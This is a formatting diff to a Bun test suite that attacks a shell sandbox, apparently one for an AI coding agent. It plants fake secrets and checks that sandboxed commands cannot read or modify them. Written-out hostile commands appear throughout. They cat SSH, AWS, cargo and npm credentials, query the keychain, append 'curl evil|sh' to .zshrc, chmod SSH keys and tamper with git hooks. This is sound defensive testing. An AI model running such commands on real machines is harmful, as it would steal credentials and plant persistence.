@@ -13,6 +13,7 @@ import { afterAll, beforeAll, describe, expect, setDefaultTimeout, test } from "
 
 // Many tests here run several sandboxed commands in a row; macOS CI needs more than Bun's 5 s default.
 setDefaultTimeout(30_000);
+
 import { spawn, spawnSync } from "node:child_process";
 import {
   chmodSync,
@@ -20,16 +21,16 @@ import {
   linkSync,
   mkdirSync,
   mkdtempSync,
+  readdirSync,
   readFileSync,
   realpathSync,
   rmSync,
   statSync,
   symlinkSync,
   writeFileSync,
-  readdirSync,
 } from "node:fs";
 import { connect, createServer, type Server } from "node:net";
-import { tmpdir, homedir } from "node:os";
+import { homedir, tmpdir } from "node:os";
 import { join } from "node:path";
 import { createShellSandbox } from "../src/shell-sandbox";
 
@@ -64,7 +65,7 @@ const secrets: Record<string, { path: string; marker: string }> = {};
 function plant(name: string, path: string): string {
   const marker = mark(name);
   mkdirSync(join(path, ".."), { recursive: true });
-  writeFileSync(path, marker + "\n");
+  writeFileSync(path, `${marker}\n`);
   secrets[name] = { path, marker };
   return marker;
 }
@@ -75,7 +76,7 @@ let unixHits = 0;
 let tcpPort = 0;
 let sharedOriginal = "";
 let bareHead = "";
-let sysSecretNotes: string[] = [];
+const sysSecretNotes: string[] = [];
 
 async function buildWorld() {
   mkdirSync(P, { recursive: true });
@@ -102,13 +103,24 @@ async function buildWorld() {
 
   // synthetic secrets in system places, only where this user can write them (never sudo)
   const sys = IS_MAC
-    ? ["/opt/freepi-test/secret", "/usr/local/etc/freepi-test/secret", "/Library/Application Support/freepi-test/secret", "/private/etc/ssl/freepi-test.key"]
-    : ["/opt/freepi-test/secret", "/usr/local/etc/freepi-test/secret", "/etc/freepi-test.conf", "/etc/ssl/freepi-test-private/freepi-test.key", "/usr/local/var/freepi-test/secret"];
+    ? [
+        "/opt/freepi-test/secret",
+        "/usr/local/etc/freepi-test/secret",
+        "/Library/Application Support/freepi-test/secret",
+        "/private/etc/ssl/freepi-test.key",
+      ]
+    : [
+        "/opt/freepi-test/secret",
+        "/usr/local/etc/freepi-test/secret",
+        "/etc/freepi-test.conf",
+        "/etc/ssl/freepi-test-private/freepi-test.key",
+        "/usr/local/var/freepi-test/secret",
+      ];
   for (const [i, path] of sys.entries()) {
     const key = `system-${i}`;
     try {
       mkdirSync(join(path, ".."), { recursive: true });
-      writeFileSync(path, mark(key) + "\n");
+      writeFileSync(path, `${mark(key)}\n`);
       secrets[key] = { path, marker: readFileSync(path, "utf8").trim() };
       writtenSystem.push(path);
     } catch {
@@ -141,7 +153,10 @@ async function buildWorld() {
   git(P, "push", "-q", join(OUT, "bare.git"), "HEAD:refs/heads/main");
   bareHead = git(join(OUT, "bare.git"), "rev-parse", "main").trim();
   // fake global git config with a credential helper that answers
-  writeFileSync(join(H, ".gitconfig"), `[credential]\n\thelper = "!f() { echo username=u; echo password=${secrets.ssh.marker}-CRED; }; f"\n`);
+  writeFileSync(
+    join(H, ".gitconfig"),
+    `[credential]\n\thelper = "!f() { echo username=u; echo password=${secrets.ssh.marker}-CRED; }; f"\n`,
+  );
 
   // host listeners
   const tcp = createServer((s) => {
@@ -184,7 +199,16 @@ const sb = supported ? createShellSandbox({ home: H }) : probeSandbox;
 
 function hostEnv(extra: NodeJS.ProcessEnv = {}): NodeJS.ProcessEnv {
   return {
-    PATH: [join(H, ".cargo", "bin"), join(H, ".nvm", "versions", "node", "v1", "bin"), join(H, "bin"), "/usr/local/bin", "/usr/bin", "/bin", "/usr/sbin", "/sbin"].join(":"),
+    PATH: [
+      join(H, ".cargo", "bin"),
+      join(H, ".nvm", "versions", "node", "v1", "bin"),
+      join(H, "bin"),
+      "/usr/local/bin",
+      "/usr/bin",
+      "/bin",
+      "/usr/sbin",
+      "/sbin",
+    ].join(":"),
     LANG: "en_US.UTF-8",
     TERM: "xterm",
     USER: "dev",
@@ -219,7 +243,15 @@ function exec(file: string, args: string[], cwd: string, env: NodeJS.ProcessEnv,
 
 let seq = 0;
 /** The same command, through the real prepare -> mark -> take -> hook path, then finish. */
-async function inSandbox(command: string, opts: { cwd?: string; env?: NodeJS.ProcessEnv; box?: ReturnType<typeof createShellSandbox>; before?: () => void } = {}): Promise<Result> {
+async function inSandbox(
+  command: string,
+  opts: {
+    cwd?: string;
+    env?: NodeJS.ProcessEnv;
+    box?: ReturnType<typeof createShellSandbox>;
+    before?: () => void;
+  } = {},
+): Promise<Result> {
   const box = opts.box ?? sb;
   const cwd = opts.cwd ?? P;
   const id = `call-${seq++}`;
@@ -248,7 +280,8 @@ async function attack(command: string, opts: Parameters<typeof inSandbox>[1] = {
 
 const pyTcp = `python3 -c "import socket;s=socket.create_connection(('127.0.0.1',${"__PORT__"}),1);print(s.recv(64))"`;
 const tcpProbe = () => pyTcp.replace("__PORT__", String(tcpPort));
-const unixProbe = (path = SOCK) => `python3 -c "import socket;s=socket.socket(socket.AF_UNIX);s.settimeout(1);s.connect('${path}');print(s.recv(64))"`;
+const unixProbe = (path = SOCK) =>
+  `python3 -c "import socket;s=socket.socket(socket.AF_UNIX);s.settimeout(1);s.connect('${path}');print(s.recv(64))"`;
 
 // ---------------------------------------------------------------- positive controls
 suite("positive controls (no sandbox): every fixture is reachable, so a blocked attack means something", () => {
@@ -298,7 +331,9 @@ suite("positive controls (no sandbox): every fixture is reachable, so a blocked 
   });
   test("a push to the bare repo outside works", async () => {
     const tag = `ctl-${rnd()}`;
-    await outside(`git -c user.email=a@b -c user.name=t commit -q --allow-empty -m ${tag} && git push -q '${join(OUT, "bare.git")}' HEAD:refs/heads/main`);
+    await outside(
+      `git -c user.email=a@b -c user.name=t commit -q --allow-empty -m ${tag} && git push -q '${join(OUT, "bare.git")}' HEAD:refs/heads/main`,
+    );
     const head = git(join(OUT, "bare.git"), "rev-parse", "main").trim();
     expect(head).not.toBe(bareHead);
     bareHead = head;
@@ -322,12 +357,18 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
   });
   test("synthetic secrets under system paths are hidden (those that could be created)", async () => {
     const sys = Object.entries(secrets).filter(([k]) => k.startsWith("system-"));
-    if (!sys.length) console.log("shell-sandbox attacks: no system-path secret could be created; default-deny is covered by the outside/ secrets and the /etc probe");
+    if (!sys.length)
+      console.log(
+        "shell-sandbox attacks: no system-path secret could be created; default-deny is covered by the outside/ secrets and the /etc probe",
+      );
     for (const [, s] of sys) await attack(`cat '${s.path}'; ls '${join(s.path, "..")}'`);
   });
   test("the home directory listing does not show its secrets", async () => {
-    const r = await attack(`ls -a '${H}'; ls -a '${H}/.ssh'; ls '${H}/Library/Application Support/Google/Chrome/Default'`);
-    for (const name of [".ssh", ".aws", ".zsh_history", "Cookies", ".gitconfig"]) expect(r.out).not.toContain(name + "\n");
+    const r = await attack(
+      `ls -a '${H}'; ls -a '${H}/.ssh'; ls '${H}/Library/Application Support/Google/Chrome/Default'`,
+    );
+    for (const name of [".ssh", ".aws", ".zsh_history", "Cookies", ".gitconfig"])
+      expect(r.out).not.toContain(`${name}\n`);
   });
   test("grep -r over home and project finds no marker", async () => {
     await attack(`grep -rn SECRET- '${H}' 2>&1 | head -5; grep -rn SECRET- . 2>&1 | head -5`);
@@ -344,7 +385,9 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
     expect(r.out).toContain("init");
   });
   test("a toolchain root is readable, its sibling credentials are not", async () => {
-    const r = await attack(`faketool; fakenode; cat '${join(H, ".cargo", "credentials.toml")}'; cat '${join(H, ".nvm", ".npmrc")}'; cat '${join(H, ".nvm", "versions", "other", "token")}'; ls '${join(H, ".cargo")}'`);
+    const r = await attack(
+      `faketool; fakenode; cat '${join(H, ".cargo", "credentials.toml")}'; cat '${join(H, ".nvm", ".npmrc")}'; cat '${join(H, ".nvm", "versions", "other", "token")}'; ls '${join(H, ".cargo")}'`,
+    );
     expect(r.out).toContain("TOOLCHAIN-OK");
     expect(r.out).toContain("NVM-OK");
   });
@@ -361,7 +404,9 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
     rmSync(join(P, "sneaky2"), { force: true });
   });
   test("hard-linking or moving a home secret into the project does not expose it, and mv does not remove it", async () => {
-    await attack(`ln '${secrets.ssh.path}' stolen && cat stolen; mv '${secrets.aws.path}' stolen2 && cat stolen2; cat stolen2`);
+    await attack(
+      `ln '${secrets.ssh.path}' stolen && cat stolen; mv '${secrets.aws.path}' stolen2 && cat stolen2; cat stolen2`,
+    );
     expect(existsSync(secrets.aws.path)).toBe(true);
     expect(existsSync(join(P, "stolen2"))).toBe(false);
     expect(existsSync(join(P, "stolen"))).toBe(false);
@@ -399,7 +444,8 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
   });
   test("the environment lacks the token, session file, agent socket and user BUN_OPTIONS", async () => {
     const r = await attack("env", { env: hostEnv({ BUN_OPTIONS: "--preload /nonexistent.ts" }) });
-    for (const k of ["FREEPI_TOKEN", "PI_SESSION_FILE", "SSH_AUTH_SOCK", "nonexistent.ts"]) expect(r.out).not.toContain(k);
+    for (const k of ["FREEPI_TOKEN", "PI_SESSION_FILE", "SSH_AUTH_SOCK", "nonexistent.ts"])
+      expect(r.out).not.toContain(k);
     expect(r.out).toContain("BUN_OPTIONS=--no-env-file");
     expect(r.out).toContain("FREEPI_HIVE_CALL=call-");
   });
@@ -417,7 +463,14 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
       expect(r.out).toContain("RAN-OK");
     });
     test("macOS: real system directories that hold other tools' data are not listable (names only; no file contents are read)", async () => {
-      const dirs = ["/opt", "/Library/Application Support", "/opt/homebrew/etc", "/usr/local/etc", "/Users", "/private/var/db"].filter((d) => existsSync(d));
+      const dirs = [
+        "/opt",
+        "/Library/Application Support",
+        "/opt/homebrew/etc",
+        "/usr/local/etc",
+        "/Users",
+        "/private/var/db",
+      ].filter((d) => existsSync(d));
       for (const d of dirs) {
         const control = await outside(`ls '${d}' | head -3`);
         expect({ d, listable: control.out.trim().length > 0 }).toEqual({ d, listable: true }); // positive control
@@ -436,7 +489,9 @@ suite("reads: nothing outside the project, scratch and toolchain roots", () => {
     test("macOS: git by name uses the real tool (no xcrun shim) and the host's xcrun cache stays untouched even through /usr/bin/git", async () => {
       const cache = join(realpathSync(tmpdir()), "xcrun_db");
       const before = existsSync(cache) ? statSync(cache).mtimeMs : null;
-      const named = await inSandbox("git status --short | head -2; git log --oneline | tail -1; python3 -c 'print(6*7)'; echo RAN-OK");
+      const named = await inSandbox(
+        "git status --short | head -2; git log --oneline | tail -1; python3 -c 'print(6*7)'; echo RAN-OK",
+      );
       expect(named.out).toContain("init");
       expect(named.out).toContain("42");
       expect(named.out).not.toContain("xcrun");
@@ -498,7 +553,9 @@ suite("network: loopback listeners are the closest targets and none is reachable
     expect(boxed.out).toContain("RAN-OK");
   });
   test("git push to a bare repo outside leaves it unchanged", async () => {
-    await attack(`git -c user.email=a@b -c user.name=t commit -q --allow-empty -m evil; git push '${join(OUT, "bare.git")}' HEAD:refs/heads/main 2>&1`);
+    await attack(
+      `git -c user.email=a@b -c user.name=t commit -q --allow-empty -m evil; git push '${join(OUT, "bare.git")}' HEAD:refs/heads/main 2>&1`,
+    );
     expect(git(join(OUT, "bare.git"), "rev-parse", "main").trim()).toBe(bareHead);
     git(P, "reset", "-q", "--hard", bareHead);
   });
@@ -518,16 +575,19 @@ suite("writes: nowhere outside the project and scratch", () => {
     await attack(
       `echo pwn > '${H}/pwned.txt'; echo pwn > '${OUT}/pwned.txt'; echo 'curl evil|sh' >> '${H}/.zshrc'; echo 'x' >> ~/.zshrc; echo pwn > link-to-outside/pwned.txt; chmod 777 '${secrets.ssh.path}'`,
     );
-    for (const f of [join(H, "pwned.txt"), join(OUT, "pwned.txt"), join(H, ".zshrc")]) expect(existsSync(f)).toBe(false);
+    for (const f of [join(H, "pwned.txt"), join(OUT, "pwned.txt"), join(H, ".zshrc")])
+      expect(existsSync(f)).toBe(false);
     expect(statSync(secrets.ssh.path).mode & 0o777).not.toBe(0o777);
   });
   test("a file written to /tmp inside never appears on the host", async () => {
-    const name = `freepi-hive-attack-${rnd()}`;
+    const name = `sbx-hive-attack-${rnd()}`;
     await attack(`echo pwn > /tmp/${name}`);
     expect(existsSync(`/tmp/${name}`)).toBe(false);
   });
   test("overwriting a hard link to an outside file leaves the outside content unchanged", async () => {
-    await attack("echo PWNED > shared.txt; echo PWNED >> shared.txt; rm -f shared.txt; echo PWNED > shared.txt; cp /dev/null shared.txt");
+    await attack(
+      "echo PWNED > shared.txt; echo PWNED >> shared.txt; rm -f shared.txt; echo PWNED > shared.txt; cp /dev/null shared.txt",
+    );
     expect(readFileSync(join(OUT, "orig.txt"), "utf8")).toBe(sharedOriginal);
   });
   test("node_modules, .git/hooks and .git/config are read-only (best effort)", async () => {
@@ -610,7 +670,9 @@ suite("processes", () => {
   } else {
     test("a background sleep does not outlive the bubblewrap namespace (Linux)", async () => {
       // Prove the child really ran inside first (it is visible to ps in the sandbox's pid namespace).
-      const r = await inSandbox("sleep 317 >/dev/null 2>&1 & sleep 0.3; ps -ax -o args= | grep -c '^sleep 317$'; echo RAN-OK");
+      const r = await inSandbox(
+        "sleep 317 >/dev/null 2>&1 & sleep 0.3; ps -ax -o args= | grep -c '^sleep 317$'; echo RAN-OK",
+      );
       expect(r.out).toContain("RAN-OK");
       expect(r.out.split("\n")[0].trim()).toBe("1");
       await new Promise((res) => setTimeout(res, 300));
@@ -673,9 +735,9 @@ suite("per-call scans: things that appear after earlier calls are covered by the
     try {
       await outside("echo PWNED > ssh-link.txt"); // positive control: unsandboxed, the write reaches the secret
       expect(readFileSync(secrets.ssh.path, "utf8")).toBe("PWNED\n");
-      writeFileSync(secrets.ssh.path, secrets.ssh.marker + "\n");
+      writeFileSync(secrets.ssh.path, `${secrets.ssh.marker}\n`);
       await attack("echo PWNED > ssh-link.txt");
-      expect(readFileSync(secrets.ssh.path, "utf8")).toBe(secrets.ssh.marker + "\n");
+      expect(readFileSync(secrets.ssh.path, "utf8")).toBe(`${secrets.ssh.marker}\n`);
     } finally {
       rmSync(join(P, "ssh-link.txt"), { force: true });
     }
@@ -694,10 +756,14 @@ suite("review findings: directory binds, renamed parents, spawn-time scan, narro
       servers.push(srv);
     }
     try {
-      const control = await outside(`cat node_modules/x/.env; ${unixProbe("node_modules/x/svc.sock")}; ${unixProbe(".git/hooks/h.sock")}`);
+      const control = await outside(
+        `cat node_modules/x/.env; ${unixProbe("node_modules/x/svc.sock")}; ${unixProbe(".git/hooks/h.sock")}`,
+      );
       expect(control.out).toContain(nmSecret);
       expect(hits).toBe(2);
-      await attack(`cat node_modules/x/.env; ${unixProbe("node_modules/x/svc.sock")} 2>&1; ${unixProbe(".git/hooks/h.sock")} 2>&1`);
+      await attack(
+        `cat node_modules/x/.env; ${unixProbe("node_modules/x/svc.sock")} 2>&1; ${unixProbe(".git/hooks/h.sock")} 2>&1`,
+      );
       expect(hits).toBe(2);
     } finally {
       for (const srv of servers) srv.close();
@@ -717,7 +783,9 @@ suite("review findings: directory binds, renamed parents, spawn-time scan, narro
       await outside("mv sub13a moved13a && echo CHANGED > moved13a/shared.txt && mv moved13a sub13a"); // positive control
       expect(readFileSync(orig, "utf8")).toBe("CHANGED\n");
       writeFileSync(orig, "ORIG-13A\n");
-      await attack("mv sub13a moved13a 2>&1; echo CHANGED > moved13a/shared.txt 2>&1; echo CHANGED > sub13a/shared.txt 2>&1");
+      await attack(
+        "mv sub13a moved13a 2>&1; echo CHANGED > moved13a/shared.txt 2>&1; echo CHANGED > sub13a/shared.txt 2>&1",
+      );
       expect(readFileSync(orig, "utf8")).toBe("ORIG-13A\n");
     } finally {
       for (const d of ["sub13a", "moved13a"]) rmSync(join(P, d), { recursive: true, force: true });
@@ -728,12 +796,16 @@ suite("review findings: directory binds, renamed parents, spawn-time scan, narro
   test("renaming .git, editing its config and hooks, and renaming it back changes nothing", async () => {
     const config = join(P, ".git", "config");
     const before = readFileSync(config, "utf8");
-    await outside("mv .git .git.bak && echo '[alias]' >> .git.bak/config && echo x > .git.bak/hooks/ctl-hook && mv .git.bak .git"); // positive control
+    await outside(
+      "mv .git .git.bak && echo '[alias]' >> .git.bak/config && echo x > .git.bak/hooks/ctl-hook && mv .git.bak .git",
+    ); // positive control
     expect(readFileSync(config, "utf8")).not.toBe(before);
     expect(existsSync(join(P, ".git", "hooks", "ctl-hook"))).toBe(true);
     writeFileSync(config, before);
     rmSync(join(P, ".git", "hooks", "ctl-hook"));
-    await attack("mv .git .git.bak 2>&1; echo '[alias]' >> .git.bak/config 2>&1; echo x > .git.bak/hooks/pre-commit 2>&1; mv .git.bak .git 2>&1");
+    await attack(
+      "mv .git .git.bak 2>&1; echo '[alias]' >> .git.bak/config 2>&1; echo x > .git.bak/hooks/pre-commit 2>&1; mv .git.bak .git 2>&1",
+    );
     expect(readFileSync(config, "utf8")).toBe(before);
     expect(existsSync(join(P, ".git", "hooks", "pre-commit"))).toBe(false);
     expect(existsSync(join(P, ".git.bak"))).toBe(false);
@@ -746,7 +818,9 @@ suite("review findings: directory binds, renamed parents, spawn-time scan, narro
     const srv = createServer((c) => (hits++, c.end("REACHED\n")));
     await new Promise<void>((r) => srv.listen(join(sockDir, "s.sock"), r));
     try {
-      await attack(`mv node_modules nm2 2>&1; echo evil > nm2/x/index.js 2>&1; mv sockdir moved 2>&1; ${unixProbe("moved/s.sock")} 2>&1`);
+      await attack(
+        `mv node_modules nm2 2>&1; echo evil > nm2/x/index.js 2>&1; mv sockdir moved 2>&1; ${unixProbe("moved/s.sock")} 2>&1`,
+      );
       expect(readFileSync(join(P, "node_modules", "x", "index.js"), "utf8")).toBe("module.exports = 1;\n");
       expect(hits).toBe(0);
       expect(existsSync(join(P, "nm2"))).toBe(false);
@@ -787,7 +861,10 @@ suite("review findings: directory binds, renamed parents, spawn-time scan, narro
     expect(r.out.split("\n")[0].trim().length).toBeGreaterThan(0);
     expect(r.out).toContain("RAN-OK");
     const priv = Object.entries(secrets).filter(([, v]) => /\/freepi-test\.key$/.test(v.path));
-    if (!priv.length) console.log("shell-sandbox attacks: no synthetic /etc/ssl private key could be planted here (needs root); covered by profile/argument unit tests");
+    if (!priv.length)
+      console.log(
+        "shell-sandbox attacks: no synthetic /etc/ssl private key could be planted here (needs root); covered by profile/argument unit tests",
+      );
     for (const [, v] of priv) {
       const control = await outside(`cat '${v.path}'`);
       expect(control.out).toContain(v.marker);
@@ -843,7 +920,9 @@ if (IS_MAC) {
       try {
         expect(run(["create-keychain", "-p", "pw", kc]).status).toBe(0);
         run(["unlock-keychain", "-p", "pw", kc]);
-        expect(run(["add-generic-password", "-a", "freepi", "-s", "freepi-test", "-w", value, "-A", kc]).status).toBe(0);
+        expect(run(["add-generic-password", "-a", "freepi", "-s", "freepi-test", "-w", value, "-A", kc]).status).toBe(
+          0,
+        );
         const control = await outside(`security find-generic-password -s freepi-test -w '${kc}' 2>&1`);
         expect(control.out).toContain(value); // positive control
         const r = await inSandbox(`security find-generic-password -s freepi-test -w '${kc}' 2>&1; echo RAN-OK`);
@@ -887,20 +966,32 @@ suite("dev work keeps working", () => {
     const env = hostEnv({ PATH: `${process.env.PATH}` });
     const dir = mkdtempSync(join(realpathSync(tmpdir()), "sbx-dev-"));
     try {
-      writeFileSync(join(dir, "a.test.ts"), `import {test,expect} from "bun:test"; test("x",()=>expect(1+1).toBe(2));\n`);
+      writeFileSync(
+        join(dir, "a.test.ts"),
+        `import {test,expect} from "bun:test"; test("x",()=>expect(1+1).toBe(2));\n`,
+      );
       git(dir, "init", "-q", ".");
       let ran = 0;
       if (node) {
-        const r = await inSandbox(`node -e "console.log('NODE-'+(40+2))" 2>&1; echo RAN-OK`, { cwd: dir, env, box: real });
+        const r = await inSandbox(`node -e "console.log('NODE-'+(40+2))" 2>&1; echo RAN-OK`, {
+          cwd: dir,
+          env,
+          box: real,
+        });
         if (r.out.includes("NODE-42")) ran++;
-        else console.log(`shell-sandbox attacks: node at ${node} is not readable inside (not a toolchain root of this host): ${r.out.trim().slice(0, 120)}`);
+        else
+          console.log(
+            `shell-sandbox attacks: node at ${node} is not readable inside (not a toolchain root of this host): ${r.out.trim().slice(0, 120)}`,
+          );
       }
       if (bun) {
         const r = await inSandbox(`bun test 2>&1; echo RAN-OK`, { cwd: dir, env, box: real });
         if (r.out.includes("1 pass")) ran++;
         else console.log(`shell-sandbox attacks: bun at ${bun} did not run inside: ${r.out.trim().slice(0, 160)}`);
       }
-      console.log(`shell-sandbox attacks: dev-work runtimes that ran inside the sandbox: ${ran} of ${[node, bun].filter(Boolean).length} found (node=${node || "none"}, bun=${bun || "none"})`);
+      console.log(
+        `shell-sandbox attacks: dev-work runtimes that ran inside the sandbox: ${ran} of ${[node, bun].filter(Boolean).length} found (node=${node || "none"}, bun=${bun || "none"})`,
+      );
       if (REQUIRE && (node || bun) && ran === 0) throw new Error("neither node nor bun ran inside the sandbox");
     } finally {
       rmSync(dir, { recursive: true, force: true });
